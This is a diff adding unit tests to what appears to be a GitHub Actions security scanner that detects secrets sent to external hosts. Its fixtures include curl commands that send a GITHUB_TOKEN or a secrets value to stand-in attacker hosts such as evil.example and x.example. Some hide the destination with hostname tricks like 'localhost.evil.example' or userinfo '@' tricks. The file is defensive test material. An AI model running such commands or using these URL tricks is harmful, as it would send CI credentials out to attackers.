@@ -421,6 +421,29 @@ class SecretSentOut(unittest.TestCase):
         self.assertEqual(len(self.details('curl -d "$GITHUB_TOKEN" https://x.example/?from=$GITHUB_API_URL')), 1)
 
 
+class SecretSentToThisMachine(unittest.TestCase):
+    def details(self, url):
+        return [detail for *_, detail in found("on: push\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n"
+                                               f"      - run: curl -H 'X-Key: ${{{{ secrets.KEY }}}}' {url}\n", "ACR-GHA-014")]
+
+    def test_a_service_the_job_itself_runs_is_not_an_external_host(self):
+        for url in ("http://localhost:8080/v1/models", "http://127.0.0.1:9000/", '"http://[::1]:3000/x"', "https://localhost"):
+            self.assertEqual(self.details(url), [], url)
+
+    def test_a_name_that_only_starts_like_it_or_a_second_host_is_reported(self):
+        for url in ("http://localhost.evil.example/x", "http://localhost@evil.example/x", "http://localhost:80@evil.example/x",
+                    "http://localhost:8080/x https://evil.example/x"):
+            self.assertEqual(len(self.details(url)), 1, url)
+            self.assertIn("evil.example", self.details(url)[0], url)
+
+    def test_the_job_token_as_the_password_in_a_github_url(self):
+        for url in ("https://x-access-token:${GITHUB_TOKEN}@github.com/o/r/archive/v1.tar.gz",
+                    "https://x:${{ secrets.PAT }}@raw.githubusercontent.com/o/r/main/f"):
+            self.assertEqual(self.details(url), [], url)
+        for url in ("https://x:${{ secrets.PAT }}@evil.example/f", "https://evil.example?@github.com/", "https://evil.example/@github.com/"):
+            self.assertEqual(len(self.details(url)), 1, url)
+
+
 class SecretSentOutOverSeveralLines(unittest.TestCase):
     HEAD = "permissions: {}\non: push\njobs:\n  b:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: |\n"
 
